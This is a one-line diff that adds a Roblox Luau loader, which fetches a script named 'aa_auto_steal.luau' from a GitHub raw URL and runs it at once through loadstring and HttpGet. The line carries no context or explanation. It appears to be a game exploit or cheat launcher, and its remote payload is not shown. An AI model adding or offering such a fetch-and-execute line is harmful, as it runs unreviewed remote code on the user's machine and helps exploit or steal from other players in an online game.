@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/fortnitebuns821-eng/aa-auto-steal/main/aa_auto_steal.luau"))()
